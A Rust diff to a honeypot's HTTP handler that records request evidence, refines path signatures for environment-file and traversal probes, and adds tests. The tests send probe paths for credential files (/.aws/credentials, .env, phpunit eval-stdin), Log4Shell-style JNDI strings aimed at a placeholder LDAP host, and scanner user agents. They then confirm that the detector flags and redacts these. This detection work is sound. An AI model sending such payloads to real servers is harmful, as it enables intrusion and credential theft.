@@ -5,7 +5,8 @@
 
 use anyhow::{bail, Context, Result};
 use sentinel_core::{
-    BoundedStr, Event, EventKind, HoneypotConfig, HoneypotProtocol, HttpMeta, Service,
+    inspect_http, BoundedStr, Event, EventKind, HoneypotConfig, HoneypotProtocol, HttpEvidence,
+    HttpMeta, Service,
 };
 use std::{
     collections::HashMap,
@@ -425,6 +426,7 @@ struct Request {
     method: String,
     path: String,
     user_agent: String,
+    evidence: HttpEvidence,
     auth_attempt: bool,
     body_len: usize,
 }
@@ -475,7 +477,7 @@ async fn serve_http(
         }
         bytes.extend_from_slice(&chunk[..count]);
     };
-    let (status, method, path, user_agent, auth_attempt) = match parsed {
+    let (status, method, path, user_agent, evidence, auth_attempt) = match parsed {
         Ok(request) => (
             if request.auth_attempt {
                 401
@@ -487,9 +489,17 @@ async fn serve_http(
             request.method,
             request.path,
             request.user_agent,
+            Some(request.evidence),
             request.auth_attempt,
         ),
-        Err(status) => (status, String::new(), "/".into(), String::new(), false),
+        Err(status) => (
+            status,
+            String::new(),
+            "/".into(),
+            String::new(),
+            None,
+            false,
+        ),
     };
     // Only constant responses are written. Attacker input is never reflected.
     let response = apache_response(status, method == "HEAD");
@@ -513,6 +523,7 @@ async fn serve_http(
         path: BoundedStr::new(&path),
         status,
         user_agent: BoundedStr::new(&user_agent),
+        evidence,
     });
     Ok(event)
 }
@@ -607,6 +618,7 @@ fn parse_request(bytes: &[u8]) -> std::result::Result<Request, u16> {
         method: method.into(),
         path: path_signature(path).into(),
         user_agent: agent_signature(user_agent).into(),
+        evidence: inspect_http(target, user_agent),
         auth_attempt,
         body_len: content_length.unwrap_or(0),
     })
@@ -618,11 +630,10 @@ fn parse_request(bytes: &[u8]) -> std::result::Result<Request, u16> {
 // constants when investigating new campaigns.
 fn path_signature(path: &str) -> &'static str {
     let path = path.to_ascii_lowercase();
-    if path.contains("../") || path.contains("%2e") || path.contains("/etc/passwd") {
+    if path.contains("../") || path.contains("/etc/passwd") {
         return "/[path-traversal]";
     }
     for (pattern, signature) in [
-        ("/.env", "/.env"),
         ("/.git", "/.git"),
         ("/wp-login.php", "/wp-login.php"),
         ("/wp-admin", "/wp-admin"),
@@ -639,6 +650,14 @@ fn path_signature(path: &str) -> &'static str {
         if path.contains(pattern) {
             return signature;
         }
+    }
+    // Retain the historical safe label for actual environment-file probes,
+    // without turning ordinary /.envoy paths into exploit findings.
+    if path
+        .split('/')
+        .any(|part| part == ".env" || part.starts_with(".env."))
+    {
+        return "/.env";
     }
     if path == "/" {
         "/"
@@ -676,6 +695,102 @@ fn agent_signature(agent: &str) -> &'static str {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    async fn http_event_from_wire(target: &str, agent: &str) -> Event {
+        let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let address = listener.local_addr().unwrap();
+        let server = tokio::spawn(async move {
+            let (mut socket, _) = listener.accept().await.unwrap();
+            serve_http(
+                &mut socket,
+                &HoneypotConfig::default(),
+                "198.51.100.90:45000".parse().unwrap(),
+                address.port(),
+            )
+            .await
+            .unwrap()
+        });
+        let mut socket = TcpStream::connect(address).await.unwrap();
+        let request =
+            format!("GET {target} HTTP/1.1\r\nHost: localhost\r\nUser-Agent: {agent}\r\n\r\n");
+        socket.write_all(request.as_bytes()).await.unwrap();
+        let mut response = Vec::new();
+        socket.read_to_end(&mut response).await.unwrap();
+        assert!(String::from_utf8_lossy(&response).contains("Server: Apache/2.2.22 (Unix)"));
+        server.await.unwrap()
+    }
+
+    #[tokio::test]
+    async fn redacted_wire_probes_preserve_signature_evidence() {
+        let cfg = sentinel_core::Config::default();
+        let mut detector = sentinel_detect::Detector::new(&cfg);
+        for target in [
+            "/actuator/env",
+            "/.aws/credentials",
+            "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+            "/%252eenv",
+            "/search?q=${${::-j}${::-n}${::-d}${::-i}:ldap://example.invalid/x}",
+        ] {
+            let event = http_event_from_wire(target, "browser").await;
+            let finding = detector.evaluate(&event, 0);
+            assert!(
+                finding.rules.iter().any(|rule| rule == "http_exploit_path"),
+                "missed {target}"
+            );
+            let serialized = serde_json::to_string(&event).unwrap();
+            assert!(!serialized.contains("example.invalid"));
+        }
+        for agent in ["nuclei", "wpscan", "dirbuster", "gobuster"] {
+            let event = http_event_from_wire("/", agent).await;
+            assert_eq!(event.http.as_ref().unwrap().user_agent.as_str(), "other");
+            let finding = detector.evaluate(&event, 1);
+            assert!(finding
+                .rules
+                .iter()
+                .any(|rule| rule == "scanner_user_agent"));
+        }
+        let event = http_event_from_wire(
+            "/",
+            "${${lower:j}${lower:n}${lower:d}${lower:i}:ldap://example.invalid}",
+        )
+        .await;
+        assert!(detector
+            .evaluate(&event, 2)
+            .rules
+            .iter()
+            .any(|rule| rule == "http_exploit_path"));
+    }
+
+    #[tokio::test]
+    async fn distinct_wire_paths_are_counted_without_retaining_them() {
+        let cfg = sentinel_core::Config::default();
+        let mut detector = sentinel_detect::Detector::new(&cfg);
+        let mut last = sentinel_core::Finding::default();
+        for n in 0..30 {
+            let event = http_event_from_wire(
+                &format!("/unique-probe-{n}?password=private-value"),
+                "browser",
+            )
+            .await;
+            assert_eq!(event.http.as_ref().unwrap().path.as_str(), "/[other]");
+            let serialized = serde_json::to_string(&event).unwrap();
+            assert!(!serialized.contains("unique-probe"));
+            assert!(!serialized.contains("private-value"));
+            last = detector.evaluate(&event, n);
+        }
+        assert!(last.rules.iter().any(|rule| rule == "http_scan"));
+    }
+
+    #[tokio::test]
+    async fn ordinary_envoy_and_encoded_dot_paths_are_not_exploits() {
+        let cfg = sentinel_core::Config::default();
+        let mut detector = sentinel_detect::Detector::new(&cfg);
+        for path in ["/.envoy/config", "/ordinary%2efile"] {
+            let event = http_event_from_wire(path, "browser").await;
+            let finding = detector.evaluate(&event, 0);
+            assert!(!finding.rules.iter().any(|rule| rule == "http_exploit_path"));
+        }
+    }
 
     #[test]
     fn strict_framing_and_sensitive_field_removal() {
